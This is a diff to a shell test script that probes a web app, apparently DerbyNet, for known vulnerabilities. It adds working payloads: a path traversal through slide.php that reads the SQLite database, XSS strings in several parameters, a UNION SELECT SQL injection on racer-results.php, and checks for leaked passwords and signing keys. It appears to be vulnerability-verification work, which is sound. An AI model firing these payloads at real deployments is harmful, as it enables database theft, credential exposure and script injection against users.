@@ -62,6 +62,15 @@ for up in '..%252f' '..%252f..%252f' '..%252f..%252f..%252f'; do
 done > "$W/o"
 check "$(has password < "$W/o")" "photo.php traverses with an encoded file name"
 
+# Any slides folder beside the database will do, so borrow the photo folder.
+dirs=$(boss "$U/action.php?query=settings.list&key=photo-directory,slideshow-directory")
+boss "$U/action.php" -d action=settings.write -o /dev/null \
+     --data-urlencode "slideshow-dir=$(jq -r '.settings["photo-directory"] // ""' <<< "$dirs")"
+curl -s -m 20 --path-as-is "$U/slide.php/..%252fderbynet.sqlite3" | head -c 15 > "$W/o"
+boss "$U/action.php" -d action=settings.write -o /dev/null \
+     --data-urlencode "slideshow-dir=$(jq -r '.settings["slideshow-directory"] // ""' <<< "$dirs")"
+check "$(has 'SQLite format' < "$W/o")" "slide.php serves the race database"
+
 anon "$U/action.php" -F action=video.upload -F "video=@$W/evil.php;type=video/webm;filename=evil.php" > "$W/o"
 check $([ "$(code < "$W/o")" = success ] && echo 1 || echo 0) "video.upload stores a PHP file"
 
@@ -80,6 +89,13 @@ for kind in racer award; do
 done
 boss "$U/playlist.php" -G --data-urlencode "back='\"><script>alert(1)</script>" > "$W/o"
 check "$(has '"><script>alert(1)' < "$W/o")" "playlist.php back XSS (CVE-2024-30929)"
+boss "$U/photo-thumbs.php" -G --data-urlencode "back='><script>alert(1)</script>" > "$W/o"
+check "$(has "'><script>alert(1)" < "$W/o")" "photo-thumbs.php back XSS"
+curl -s -m 20 -o /dev/null "$U/kiosk.php" -G --data-urlencode 'address="><img src=x onerror=alert(1)>'
+boss "$U/action.php?query=poll.kiosk.all" > "$W/o"
+check "$(has '<img src=x' < "$W/o")" "kiosk address XSS on the dashboard"
+curl -s -m 20 "$U/racer-results.php" -G --data-urlencode "racerid=0 UNION SELECT 1,'x',1,1,1,0,0,1,1,'PWN'||'ED','PWN'||'ED','','',1,roundid FROM Rounds --" > "$W/o"
+check "$(has PWNED < "$W/o")" "racer-results.php SQL injection"
 # The injected query stays valid only if the ids parameter reaches SQL verbatim.
 a=$(curl -s -m 20 -o /dev/null -w '%{http_code}' "$U/render-document.php/award/SimpleAwardDocument?ids=0)%20AND%20nosuchcolumn%3D(1")
 b=$(curl -s -m 20 -o /dev/null -w '%{http_code}' "$U/render-document.php/award/SimpleAwardDocument?ids=0")
@@ -110,6 +126,13 @@ anon "$U/action.php?query=settings.list" > "$W/o"
 check "$(has hunter2 < "$W/o")" "settings.list reveals the ballot password"
 anon "$U/action.php?query=settings.list" > "$W/o"
 check "$(has sqlite: < "$W/o")" "settings.list reveals the database path"
+anon "$U/preferences.php" > "$W/o"
+check "$(has hunter2 < "$W/o")" "preferences.php reveals the ballot password"
+boss "$U/checkin.php" -o /dev/null
+anon "$U/action.php?query=stats" > "$W/o"
+check "$(grep -qE 'hunter2|mcheckin-token-key' "$W/o" && echo 1 || echo 0)" "stats reveals passwords or signing keys"
+boss "$U/action.php?query=stats" > "$W/o"
+check "$(has mcheckin-token-key < "$W/o")" "stats shows officials the signing key"
 boss "$U/action.php" -d action=settings.write -d ballot_password= >/dev/null
 anon "$U/action.php?query=snapshot.get" > "$W/o"
 check "$(has 'RegistrationInfo' < "$W/o")" "snapshot.get exports the roster"
